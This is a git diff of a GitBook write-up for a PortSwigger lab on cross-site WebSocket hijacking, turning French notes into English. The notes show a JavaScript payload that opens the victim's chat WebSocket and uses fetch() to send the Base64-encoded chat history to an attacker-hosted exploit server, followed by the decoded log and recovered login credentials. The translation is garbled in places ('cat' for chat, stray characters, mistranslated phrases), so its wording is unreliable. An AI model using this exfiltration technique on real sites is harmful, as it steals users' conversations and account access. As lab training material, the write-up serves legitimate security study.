@@ -1,19 +1,38 @@
 ---
+description: >-
+  Cross-Site WebSocket Hijacking notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: plug
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Cross-Site WebSocket Hijacking
 
-# Détournement de WebSocket inter-sites
-
-### Cross-site WebSocket hijacking
+### Cross-site WebSocket Hijacking
 
 {% embed url="https://portswigger.net/web-security/websockets/cross-site-websocket-hijacking/lab" %}
 
-L’application est une boutique en ligne disposant d’une fonctionnalité de **chat en direct** implémentée à l’aide de **WebSockets**.\
-À chaque visite de la page de chat, **l’intégralité de l’historique de la conversation est automatiquement chargée**, sans contrôle strict de l’origine de la requête.
+The app is an online store with a **live chat** feature implemented using **WebSockets**. \
+Every time you visit the chat page, **the entire conversation history is automatically loaded**, without strict control of the origin of the query.
 
 <figure><img src="../../.gitbook/assets/{94E83C7A-8139-4ADB-9792-CB0929065B1A}.png" alt=""><figcaption></figcaption></figure>
 
-Les messages échangés utilisent le format JSON suivant :
+The messages exchanged use the following JSON format:
 
 ```json
 {
@@ -24,24 +43,24 @@ Les messages échangés utilisent le format JSON suivant :
 
 <figure><img src="../../.gitbook/assets/{94C75783-8DC8-4A12-8F33-DBDDBDF1AAC3}.png" alt=""><figcaption></figcaption></figure>
 
-Exfiltrer l’historique du chat de la victime via une attaque de **détournement de WebSocket inter-sites**, puis utiliser les informations récupérées pour accéder à son compte.
+Exfil the history of the victim's cat through an attack of ** WebSocket hijacking intersite**, then use the recovered information to access his account.
 
 ***
 
-#### Principe de l’attaque
+#### Principe De L’attaque
 
-L’**Exploit Server** est utilisé pour héberger un payload HTML/JavaScript qui :
+L的**Exploit Server** is used to host an HTML/JavaScript payload that:
 
-1. Établit une connexion WebSocket vers le serveur de chat cible.
-2. Envoie le message requis pour initialiser la communication (`READY`).
-3. Intercepte tous les messages reçus via le WebSocket.
-4. Exfiltre ces messages vers l’Exploit Server après encodage en Base64.
+1. Establishes a WebSocket connection to the target chat server.
+2. Sends the required message to initialize the communication (`READY`).
+3. Intercept all messages received via the WebSocket.
+4. Exfil these messages to the Exploit Server after encoding in Base64.
 
 ***
 
-#### Payload utilisé
+#### Payload Used
 
-Un fichier `data.js` est créé avec le contenu suivant :
+A `data.js` file is created with the following content:
 
 ```javascript
 <script>
@@ -55,13 +74,13 @@ fetch("https://exploit-0ac70073043f200fea802ec601950065.exploit-server.net/?data
 </script>
 ```
 
-Ce script s’exécute dans le navigateur de la victime lorsqu’elle visite l’Exploit Server et exploite automatiquement sa session authentifiée.
+This script runs in the victim's browser when she visits the Exploit Server and automatically runs its authenticated session.
 
 <figure><img src="../../.gitbook/assets/{34FBE443-4C58-4F8A-87E7-D301BD0EF96D}.png" alt=""><figcaption></figcaption></figure>
 
-#### Données exfiltrées
+#### Exfiled Data
 
-Le serveur d’exploitation reçoit plusieurs chaînes encodées en Base64, par exemple :
+The operating server receives several strings encoded in Base64, for example:
 
 {% code overflow="wrap" %}
 ```bash
@@ -73,7 +92,7 @@ eyJ1c2VyIjoiQ09OTkVDVEVEIiwiY29udGVudCI6Ii0tIE5vdyBjaGF0dGluZyB3aXRoIEhhbCBQbGlu
 ```
 {% endcode %}
 
-Après décodage, l’historique complet du chat est reconstitué :
+After decoding, the complete history of the cat is reconstituted:
 
 ```json
 {"user":"Hal Pline","content":"Hello, how can I help?"}
@@ -83,11 +102,11 @@ Après décodage, l’historique complet du chat est reconstitué :
 {"user":"CONNECTED","content":"-- Now chatting with Hal Pline --"}
 ```
 
-#### Résultat
+#### Result
 
-Les informations sensibles récupérées permettent d’identifier les identifiants de la victime :
+The sensitive information recovered allows identification of the victim's identifiers:
 
-* **Utilisateur** : carlos
-* **Mot de passe** : `bijj9k61m8bjv18ug67u`
+* **User**: carlos
+* **Password**: `bijj9k61m8bjv18ug67u`
 
-Ces identifiants peuvent ensuite être utilisés pour se connecter au compte de Carlos et valider le laboratoire.
+These identifiers can then be used to connect to Carlos' account and validate the lab.
